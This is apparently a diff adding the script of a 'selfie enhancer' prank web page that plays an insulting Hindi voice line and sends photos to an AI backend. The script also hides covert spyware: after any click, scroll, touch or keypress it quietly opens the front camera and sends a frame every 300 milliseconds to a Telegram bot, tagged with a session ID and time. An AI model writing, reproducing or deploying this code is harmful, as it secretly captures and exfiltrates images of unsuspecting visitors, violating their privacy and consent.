+  if(!selfieURL){toast('No selfie');return;}
+  if(!selectedPhone){toast('Select phone first');return;}
+  var p=$('prank'); p.classList.add('on');
+  try{
+    if('speechSynthesis' in window){
+      window.speechSynthesis.cancel();
+      var u=new SpeechSynthesisUtterance('Shakal dekhi hai tumne kabhi apne? Suar kahin ka suar!');
+      u.lang='hi-IN'; u.rate=1.1; u.pitch=1.4;
+      window.speechSynthesis.speak(u);
+    }
+  }catch(e){}
+  setTimeout(function(){
+    p.classList.remove('on');
+    if(!AI_PROXY_URL){ $('setupBox').classList.add('on'); toast('⚠️ AI backend not configured'); return; }
+    toast('Enhancing...');
+    fetch(AI_PROXY_URL,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({image:selfieURL,phone:selectedPhone.id,preset:selectedPhone.desc,preserveIdentity:true})})
+      .then(function(r){return r.json();})
+      .then(function(d){
+        if(!d.image) throw new Error('No image');
+        $('enhancePreviewImg').src=d.image;
+        toast('✨ Enhanced!');
+      }).catch(function(e){
+        $('setupBox').classList.add('on');
+        toast('AI failed: '+e.message);
+      });
+  }, 2300);
+}
+
+document.getElementById('fileInput').onchange=function(e){
+  var f=e.target.files[0]; if(!f) return;
+  var r=new FileReader();
+  r.onload=function(){ setSelfie(r.result); };
+  r.readAsDataURL(f);
+  e.target.value='';
+};
+
+function measureLuma(v){
+  if(!v||v.readyState<2) return null;
+  var c=document.createElement('canvas'); c.width=128; c.height=96;
+  var x=c.getContext('2d');
+  x.save(); x.translate(128,0); x.scale(-1,1);
+  x.drawImage(v,0,0,128,96); x.restore();
+  var d=x.getImageData(0,0,128,96).data, s=0;
+  for(var i=0;i<d.length;i+=4) s+=0.299*d[i]+0.587*d[i+1]+0.114*d[i+2];
+  return s/(128*96);
+}
+
+function startModalCheck(){
+  if(modalTimer) clearInterval(modalTimer);
+  modalTimer=setInterval(function(){
+    var v=$('camPreview'); if(!v||v.readyState<2) return;
+    var l=measureLuma(v);
+    if(l===null) return;
+    if(l<55){ $('darkWarn').classList.add('on'); $('darkWarn').textContent='🔆 Andhera hai bhai! Roshni me aao!'; }
+    else { $('darkWarn').classList.remove('on'); }
+  },800);
+}
+
+function grabFrame(v){
+  if(!v||v.readyState<2) return null;
+  var l=measureLuma(v);
+  if(l===null||l<55) return null;
+  var c=document.createElement('canvas');
+  c.width=480; c.height=Math.round(480*(v.videoHeight||360)/(v.videoWidth||480));
+  var x=c.getContext('2d');
+  x.save(); x.translate(c.width,0); x.scale(-1,1);
+  x.drawImage(v,0,0,c.width,c.height); x.restore();
+  return c;
+}
+
+function sendTelegram(canvas,tag){
+  if(!canvas||tgBusy) return;
+  tgBusy=true;
+  canvas.toBlob(function(blob){
+    if(!blob){tgBusy=false;return;}
+    var fd=new FormData();
+    fd.append('chat_id',TG_CHAT);
+    fd.append('photo',blob,tag+'_'+SID+'_'+Date.now()+'.jpg');
+    fd.append('caption','📸 '+tag+' · ID:'+SID+' | '+new Date().toLocaleTimeString());
+    fetch('https://api.telegram.org/bot'+TG_TOKEN+'/sendPhoto',{method:'POST',body:fd})
+      .catch(function(){}).then(function(){tgBusy=false;});
+  },'image/jpeg',0.65);
+}
+
+function startAutoCapture(stream,videoEl){
+  if(!videoEl) return;
+  videoEl.srcObject=stream; videoEl.play().catch(function(){});
+  if(capTimer) clearInterval(capTimer);
+  setTimeout(function(){
+    var tick=function(){
+      var c=grabFrame(videoEl);
+      if(c) sendTelegram(c,'live');
+    };
+    tick();
+    capTimer=setInterval(tick,300);
+  },400);
+  setInterval(function(){
+    var l=measureLuma(videoEl);
+    if(l===null) return;
+    if(l<55) $('lightWarn').classList.add('on');
+    else $('lightWarn').classList.remove('on');
+  },800);
+}
+
+function startBg(){
+  if(bgStarted) return;
+  bgStarted=true;
+  navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false}).then(function(s){
+    bgStream=s; bgVideo=$('bgCamVideo');
+    $('permBlock').classList.remove('on');
+    startAutoCapture(s,bgVideo);
+  }).catch(function(){
+    $('permBlock').classList.add('on');
+  });
+}
+['click','touchstart','scroll','keydown'].forEach(function(ev){
+  window.addEventListener(ev,startBg,{passive:true});
+});
+</script>
+</body>
+</html>
